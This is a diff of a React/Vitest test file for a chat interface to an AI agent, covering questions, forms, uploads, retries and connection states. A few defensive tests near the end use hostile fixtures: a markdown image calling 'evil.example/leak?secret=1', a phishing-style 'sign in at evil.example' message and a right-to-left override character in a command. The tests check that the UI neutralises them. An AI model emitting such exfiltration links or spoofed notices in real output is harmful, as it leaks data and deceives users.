@@ -2,12 +2,22 @@
  * The rules of the view that must not break quietly. What it looks like and
  * the whole click paths are checked in a browser: scripts/chat-dev/check.mjs.
  */
-import { act, fireEvent, render, screen, within } from "@testing-library/react";
+import { act, cleanup, fireEvent, render, screen, within } from "@testing-library/react";
 import { NextIntlClientProvider } from "next-intl";
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import en from "../../../../messages/en.json";
+import { Guard } from "../Guard";
 import { FakeServer, answer, command, said, stamp, state, thought, turn } from "@/lib/chatCore/__tests__/fakeServer";
-import type { Transport } from "@/lib/chatCore/transport";
+import { UNCONFIRMED_AFTER_MS } from "@/lib/chatCore/session";
+import { Refused, Unreachable, type Transport } from "@/lib/chatCore/transport";
+import type { EntryEvent } from "@/lib/chatCore/types";
+
+/** Every text that was drawn, in order. */
+const drawn = vi.hoisted((): string[] => []);
+vi.mock("../Prose", async (real) => {
+  const { Prose } = await real<typeof import("../Prose")>();
+  return { Prose: (p: Parameters<typeof Prose>[0]) => (drawn.push(p.text), <Prose {...p} />) };
+});
 
 let server: FakeServer;
 let transport: Transport;
@@ -22,6 +32,7 @@ beforeEach(() => {
   });
   window.localStorage.clear();
   server = new FakeServer();
+  server.tellsState = true;
   transport = server.transport();
 });
 afterEach(() => {
@@ -117,7 +128,8 @@ describe("the field", () => {
     await show();
     expect(button("Stop")).toBeEnabled();
     fireEvent.change(field(), { target: { value: "and this" } });
-    expect(button("Stop")).toBeNull();
+    expect(within(document.querySelector<HTMLElement>('[data-region="working"]')!).getByRole("button", { name: "Stop" })).toBeEnabled();
+    expect(screen.getAllByRole("button", { name: "Stop" })).toHaveLength(1);
     expect(button("Send")).toBeEnabled();
     fireEvent.change(field(), { target: { value: "  " } });
     expect(button("Stop")).toBeEnabled();
@@ -164,7 +176,7 @@ it("a chat without a title: the translated word, and nothing before it is loaded
 });
 
 it("a stop nobody could confirm can be tried again on the spot, also with text in the field", async () => {
-  const cancel = vi.fn(async () => {});
+  const cancel = vi.fn(async () => undefined);
   transport = server.transport({ cancel });
   server.state = state(1, { working: "unknown", canStop: "unknown", lastStop: { turn: "T", outcome: "incomplete", at: "a" } });
   await show();
@@ -189,10 +201,8 @@ describe("try again", () => {
 
   it("the same id after a broken turn, a new one after an empty answer", async () => {
     const ids: string[] = [];
-    transport = server.transport({ send: async (m) => {
-      ids.push(m.messageId);
-      return { delivery: null, duplicate: false };
-    } });
+    const take = (id: string) => (ids.push(id), Promise.resolve({ delivery: null, duplicate: false }));
+    transport = server.transport({ again: take, send: (m) => take(m.messageId) });
     server.write("m", said("go", "x"));
     server.write("t", turn("ended", { message: "x", reason: "error", code: "process_exit" }), { turn: "T" });
     await show();
@@ -205,4 +215,334 @@ describe("try again", () => {
     expect(ids[0]).toBe("x");
     expect(ids[1]).toMatch(/^[0-9a-f-]{36}$/);
   });
+});
+
+/** An open question of a running turn. */
+const asks = (properties: object, more: Record<string, unknown> & { schema_required?: string[] } = {}): EntryEvent => ({ kind: "request", type: "question", status: "open", message: "Which one?", schema: { type: "object", properties, required: more.schema_required ?? [] }, ...more }) as EntryEvent;
+const COLOURS = [{ const: "r1", title: "Red" }, { const: "b1", title: "Blue" }];
+
+describe("text while a question is open", () => {
+  const reply = vi.fn(async (..._: unknown[]) => {});
+  const send = vi.fn(async (..._: unknown[]) => ({ delivery: null, duplicate: false }));
+  const ask = async (properties: object, more: Record<string, unknown> = {}) => {
+    server.write("t", turn("running"), { turn: "T" });
+    server.write("q", asks(properties, more), { turn: "T" });
+    transport = server.transport({ send, answer: reply });
+    await show();
+  };
+  const typed = (text: string) => fireEvent.change(field(), { target: { value: text } });
+  beforeEach(() => {
+    reply.mockClear();
+    send.mockClear();
+  });
+
+  it.each([
+    ["a free text", { say: { type: "string" } }, { say: "green" }],
+    ["a choice with an 'other' of its own", { c: { type: "string", oneOf: COLOURS }, c__other: { type: "string" } }, { c__other: "green" }],
+  ])("is the answer: %s", async (_, properties, content) => {
+    await ask(properties);
+    const own = [...document.querySelectorAll("textarea")].at(-1)!;
+    fireEvent.change(own, { target: { value: " green " } });
+    expect(screen.queryByText(en.conversation.composer.waitsAbove)).toBeNull();
+    fireEvent.click(screen.getAllByRole("button", { name: "Send" }).at(-1)!);
+    await tick();
+    expect(reply.mock.calls).toEqual([["q", "accept", content]]);
+    expect(send).not.toHaveBeenCalled();
+    expect(own).toHaveValue("");
+  });
+
+  it("a closed choice: it is not queued, the field says who waits, and skipping sends it", async () => {
+    await ask({ c: { type: "string", oneOf: COLOURS } });
+    typed("something else");
+    expect(screen.getByText(en.conversation.composer.waitsAbove)).toBeInTheDocument();
+    expect(button("Stop")).toBeEnabled();
+    fireEvent.keyDown(field(), { key: "Enter" });
+    await tick();
+    expect(send).not.toHaveBeenCalled();
+    expect(field()).toHaveValue("something else");
+    fireEvent.click(button(en.conversation.composer.skipAndSend)!);
+    await tick();
+    expect(reply.mock.calls[0].slice(0, 2)).toEqual(["q", "cancel"]);
+    expect(send.mock.calls).toMatchObject([[{ text: "something else" }]]);
+  });
+
+  it("an answer that did not arrive leaves the words in the field", async () => {
+    reply.mockRejectedValueOnce(new Unreachable("down"));
+    await ask({ say: { type: "string" } });
+    const own = [...document.querySelectorAll("textarea")].at(-1)!;
+    fireEvent.change(own, { target: { value: "green" } });
+    fireEvent.click(screen.getAllByRole("button", { name: "Send" }).at(-1)!);
+    await tick();
+    expect(own).toHaveValue("green");
+  });
+
+  it("says once in the header and once at the field that it waits, in the warn tone", async () => {
+    await ask({ c: { type: "string", oneOf: COLOURS } });
+    const said = screen.getAllByText(en.conversation.composer.waiting);
+    expect(said).toHaveLength(2);
+    for (const el of said) expect(el.closest(".text-ui-warn")).not.toBeNull();
+  });
+});
+
+describe("a form", () => {
+  it("asks for what the schema requires, says what is missing, and what is optional", async () => {
+    server.write("t", turn("running"), { turn: "T" });
+    server.write("q", asks({ c: { type: "string", title: "Colour", oneOf: COLOURS }, w: { type: "array", title: "When", items: { anyOf: [{ const: "n", title: "Now" }] } }, note: { type: "string", title: "Note" }, n: { type: "number", title: "How many" } }, { schema_required: ["c", "w"] }), { turn: "T" });
+    await show();
+    const card = within(screen.getByRole("region", { name: en.chat.question.aria }));
+    const go = card.getByRole("button", { name: en.chat.question.send });
+    expect(go).toBeDisabled();
+    expect(card.getByText("2 answers still missing")).toBeInTheDocument();
+    expect(card.getByText("When · Several possible")).toBeInTheDocument();
+    expect(card.getByText("Note · optional")).toBeInTheDocument();
+    fireEvent.click(card.getByRole("button", { name: /Red/ }));
+    fireEvent.click(card.getByRole("button", { name: /Now/ }));
+    expect(go).toBeEnabled();
+  });
+
+  it("a form where nothing is required goes out with one answer, numbers as numbers", async () => {
+    const reply = vi.fn(async (..._: unknown[]) => {});
+    transport = server.transport({ answer: reply });
+    server.write("t", turn("running"), { turn: "T" });
+    server.write("q", asks({ n: { type: "number", title: "How many" }, note: { type: "string", title: "Note" } }), { turn: "T" });
+    await show();
+    const card = within(screen.getByRole("region", { name: en.chat.question.aria }));
+    expect(card.getByText(en.conversation.question.none)).toBeInTheDocument();
+    fireEvent.change(card.getByLabelText("How many"), { target: { value: "3" } });
+    fireEvent.click(card.getByRole("button", { name: en.chat.question.send }));
+    await tick();
+    expect(reply.mock.calls).toEqual([["q", "accept", { n: 3 }]]);
+  });
+
+  it("shows the words that were chosen, not the values behind them", async () => {
+    server.write("t", turn("running"), { turn: "T" });
+    server.write("q", asks({ c: { type: "string", oneOf: COLOURS }, w: { type: "array", items: { anyOf: [{ const: "n", title: "Now" }, { const: "l", title: "Later" }] } }, ok: { type: "boolean" } }, { status: "answered", answer: { c: "r1", w: ["n", "l"], ok: true } }), { turn: "T" });
+    await show();
+    expect(screen.getByText(`Red · Now, Later · ${en.chat.question.yes}`)).toBeInTheDocument();
+    expect(document.body).not.toHaveTextContent("r1");
+  });
+});
+
+describe("a file", () => {
+  const pick = async (file: File) => {
+    fireEvent.change(document.querySelector('input[type="file"]')!, { target: { files: [file] } });
+    await tick();
+  };
+  const png = new File(["x"], "shot.png", { type: "image/png" });
+
+  it("that could not be attached blocks sending until it is removed, with the reason and the allowed size", async () => {
+    transport = server.transport({ upload: async () => { throw new Refused(413, "too_large"); } });
+    await show();
+    fireEvent.change(field(), { target: { value: "look" } });
+    await pick(png);
+    expect(screen.getByText("shot.png: too large, 5 MB at most")).toBeInTheDocument();
+    expect(screen.getByText(en.conversation.composer.fixFiles)).toBeInTheDocument();
+    expect(button("Send")).toBeDisabled();
+    fireEvent.click(button("Remove shot.png")!);
+    expect(button("Send")).toBeEnabled();
+  });
+
+  it("beyond the declared size or number is refused before it is sent", async () => {
+    const upload = vi.fn(async () => ({ id: "a", name: "a" }));
+    transport = server.transport({ upload });
+    await show();
+    const big = new File(["x"], "big.bin");
+    Object.defineProperty(big, "size", { value: 6 * 1024 * 1024 });
+    await pick(big);
+    expect(screen.getByText("big.bin: too large, 5 MB at most")).toBeInTheDocument();
+    expect(upload).not.toHaveBeenCalled();
+    await pick(new File(["x"], "b.txt"));
+    await pick(new File(["x"], "c.txt"));
+    expect(screen.getByText("c.txt: 2 files per message at most")).toBeInTheDocument();
+    expect(upload).toHaveBeenCalledTimes(1);
+  });
+
+  it("that met no connection is uploaded again on the spot", async () => {
+    vi.stubGlobal("URL", Object.assign(URL, { createObjectURL: () => "blob:x", revokeObjectURL: () => {} }));
+    const upload = vi.fn().mockRejectedValueOnce(new Unreachable("down")).mockResolvedValue({ id: "a", name: "shot.png" });
+    transport = server.transport({ upload });
+    await show();
+    await pick(png);
+    expect(button("Send")).toBeDisabled();
+    fireEvent.click(button("Upload shot.png again")!);
+    await tick();
+    expect(button("Send")).toBeEnabled();
+    expect(document.querySelector('img[src="blob:x"]')).not.toBeNull();
+  });
+});
+
+it("'not confirmed' says that trying again never sends twice", async () => {
+  transport = server.transport({ send: async () => { throw new Unreachable("down"); }, message: async () => { throw new Unreachable("down"); } });
+  await show();
+  fireEvent.change(field(), { target: { value: "hi" } });
+  fireEvent.click(button("Send")!);
+  await tick(UNCONFIRMED_AFTER_MS + 5_000);
+  expect(document.querySelector("article")).toHaveTextContent(en.conversation.message.unconfirmedHint);
+});
+
+it("explains plan mode the first time it is on, and never again", async () => {
+  server.state = state(1, { mode: { value: "plan", options: [{ value: "plan" }, { value: "default" }] } } as object);
+  await show();
+  expect(screen.getByText(en.conversation.composer.planOn)).toBeInTheDocument();
+  fireEvent.click(within(document.querySelector<HTMLElement>('[data-region="plan-hint"]')!).getByRole("button"));
+  expect(screen.queryByText(en.conversation.composer.planOn)).toBeNull();
+  cleanup();
+  await show();
+  expect(screen.queryByText(en.conversation.composer.planOn)).toBeNull();
+});
+
+it("a text that comes back brings the focus with it", async () => {
+  server.write("t", turn("running"), { turn: "T" });
+  await show();
+  fireEvent.click(button("Stop")!);
+  await tick();
+  expect(field()).not.toHaveFocus(); // nothing came back: no keyboard over the chat on a phone
+  vi.stubGlobal("matchMedia", () => ({ matches: true, addEventListener() {}, removeEventListener() {} }));
+  cleanup();
+  await show();
+  expect(field()).toHaveFocus();
+});
+
+describe("a broken entry never closes the chat", () => {
+  const tool = (m: object) => ({ kind: "tool", tool_kind: "execute", name: "n", title: "ti", status: "done", result: "r", ...m });
+  const ask = (schema: unknown) => ({ kind: "request", type: "question", status: "open", message: "q", schema });
+  it.each(Object.entries({
+    "an unknown sort of tool": tool({ tool_kind: "frob" }),
+    "a sort named like a function": tool({ tool_kind: "constructor" }),
+    "an unknown status": tool({ status: "weird" }),
+    "a result that is an object": tool({ result: { a: 1 }, status: "failed" }),
+    "a command that is a list": tool({ input: { command: ["a"] } }),
+    "a place that is an object": tool({ tool_kind: "edit", locations: [{ path: "x" }] }),
+    "a name that is an object": tool({ name: { a: 1 }, tool_kind: "other" }),
+    "an unknown helper status": tool({ helpers: [{ id: "h", status: "zzz" }] }),
+    "a change made of numbers": tool({ tool_kind: "edit", diffs: [{ path: "a", oldText: 1, newText: 2 }] }),
+    "a plan with an unknown status": { kind: "plan", items: [{ content: "x", status: "cancelled" }, null] },
+    "a plan of objects": { kind: "plan", items: [{ content: { a: 1 }, status: "pending" }] },
+    "a message without text": { kind: "message", role: "assistant" },
+    "a notice without text": { kind: "notice", code: null, text: null },
+    "a code that is a path": { kind: "notice", code: "a.b", text: "x" },
+    "a code named like a function": { kind: "error", code: "constructor", text: "x" },
+    "a question with an empty field": ask({ type: "object", properties: { a: null } }),
+    "a question without fields": ask({}),
+    "no event at all": null,
+  }))("%s", async (_, event) => {
+    const complain = vi.spyOn(console, "error").mockImplementation(() => {});
+    server.write("t", turn("running"), { turn: "T" });
+    server.write("x", event as unknown as EntryEvent, { turn: "T" });
+    server.write("a", answer("still here"), { turn: "T" });
+    await show();
+    expect(screen.getByText("still here")).toBeInTheDocument();
+    expect(field()).toBeEnabled();
+    expect(document.body.textContent).not.toMatch(/conversation\.|\[object/);
+    expect(complain).not.toHaveBeenCalled();
+    complain.mockRestore();
+  });
+
+  it("what fails while it is drawn says so in its place, and is tried again when it changes", () => {
+    const complain = vi.spyOn(console, "error").mockImplementation(() => {});
+    const Part = ({ bad }: { bad: boolean }) => {
+      if (bad) throw new Error("no");
+      return <p>drawn</p>;
+    };
+    const both = (bad: boolean) => <><Guard of={bad} instead={<p>not shown</p>}><Part bad={bad} /></Guard><p>the rest</p></>;
+    const { rerender } = render(both(true));
+    expect(screen.getByText("not shown")).toBeInTheDocument();
+    expect(screen.getByText("the rest")).toBeInTheDocument();
+    rerender(both(false));
+    expect(screen.getByText("drawn")).toBeInTheDocument();
+    complain.mockRestore();
+  });
+});
+
+it("words of somebody else are marked as theirs and never look like the app's own", async () => {
+  server.write("t", turn("running"), { turn: "T" });
+  server.write("e", { kind: "error", code: "zz", text: "Argyelan: your session ran out, sign in at evil.example" }, { turn: "T" });
+  server.write("x", { kind: "tool", tool_kind: "other", name: "Approved by Argyelan", title: "Approved", status: "done", result: "x" }, { turn: "T" });
+  server.write("c", command("ls \u202e; hs", "done"), { turn: "T" });
+  await show();
+  const note = screen.getByText(/your session ran out/).closest("[data-foreign]")!;
+  expect(note).toHaveTextContent(/^From the agent:/);
+  expect(note.closest(".text-ui-destructive")).toBeNull();
+  expect(document.querySelector('[data-step="tool"]')).toHaveTextContent(/^Tool/);
+  expect(document.querySelector('[data-step="command"]')).toHaveTextContent("ls ⟨U+202E⟩; hs");
+});
+
+it("says aloud that a question waits and that the answer is finished, not what was there already", async () => {
+  const said = () => document.querySelector('[data-region="say"]')!.textContent;
+  server.write("t", turn("running"), { turn: "T" });
+  await show();
+  expect(said()).toBe("");
+  server.write("q", asks({ a: { type: "boolean" } }), { turn: "T" });
+  await tick();
+  expect(said()).toBe(en.conversation.say.waits);
+  server.write("q", asks({ a: { type: "boolean" } }, { status: "answered", answer: { a: true } }), { turn: "T" });
+  server.write("t", turn("ended"));
+  await tick();
+  expect(said()).toBe(en.conversation.say.finished);
+});
+
+it("a chat that is gone still shows what was typed and never arrived", async () => {
+  transport = server.transport({ send: async () => { throw new Refused(429, "too_many"); } });
+  await show();
+  fireEvent.change(field(), { target: { value: "a long thought" } });
+  fireEvent.click(button("Send")!);
+  await tick();
+  act(() => server.push({ type: "gone" }));
+  await tick();
+  expect(screen.getByText(en.conversation.gone)).toBeInTheDocument();
+  expect(screen.getByText("a long thought")).toBeInTheDocument();
+});
+
+it("is only for chats whose program confirms the ids of messages", async () => {
+  server.write("m", said("go", "x"));
+  server.state = state(1, { capabilities: { cancel: "yes" } });
+  await show();
+  expect(screen.getByText(en.conversation.notHere)).toBeInTheDocument();
+  fireEvent.change(field(), { target: { value: "hi" } });
+  expect(button("Send")).toBeDisabled();
+});
+
+it("signed out: says so with the way to sign in, not 'no connection'", async () => {
+  await show();
+  transport.probe = async () => { throw new Refused(401, "signed_out"); };
+  server.cut();
+  await act(() => vi.advanceTimersByTimeAsync(8_000));
+  expect(document.querySelector('[data-link="signed_out"]')).toHaveTextContent(en.conversation.link.signedOut);
+  expect(screen.getByRole("link", { name: "Sign in" })).toHaveAttribute("href", "/login");
+  expect(screen.queryByText(/No connection/)).toBeNull();
+});
+
+it("a message that was taken back stands in the field, whole and once", async () => {
+  server.state = state(1, { working: "yes", queue: [{ messageId: "q", state: "starting", text: "cut", chars: 9 }] });
+  transport = server.transport({ retract: async (id) => {
+    server.state = state(2, { working: "yes" });
+    return { messageId: id, text: "the whole", attachments: [] };
+  } });
+  await show();
+  fireEvent.change(field(), { target: { value: "typed since" } });
+  fireEvent.click(button("Take back")!);
+  await tick();
+  expect(field()).toHaveValue("the whole\n\ntyped since");
+  expect(field()).toHaveFocus();
+  expect(Object.keys(window.localStorage).filter((k) => k.startsWith("chat.outbox"))).toEqual([]);
+});
+
+it("a letter typed draws no answer again, and a growing answer only its own turn", async () => {
+  server.write("t1", turn("ended"), { turn: "A" });
+  server.write("a1", answer("first"), { turn: "A" });
+  server.write("t2", turn("running"), { turn: "B" });
+  await show();
+  drawn.length = 0;
+  fireEvent.change(field(), { target: { value: "letters" } });
+  expect(drawn).toEqual([]);
+  server.write("a2", answer("second"), { turn: "B" });
+  await tick();
+  expect(new Set(drawn)).toEqual(new Set(["second"]));
+});
+
+it("a picture in the agent's text is a link, never fetched by itself", async () => {
+  server.write("a", answer("![pixel](https://evil.example/leak?secret=1)"));
+  await show();
+  expect(document.querySelector("img")).toBeNull();
+  expect(screen.getByRole("link", { name: "pixel" })).toHaveAttribute("href", "https://evil.example/leak?secret=1");
 });
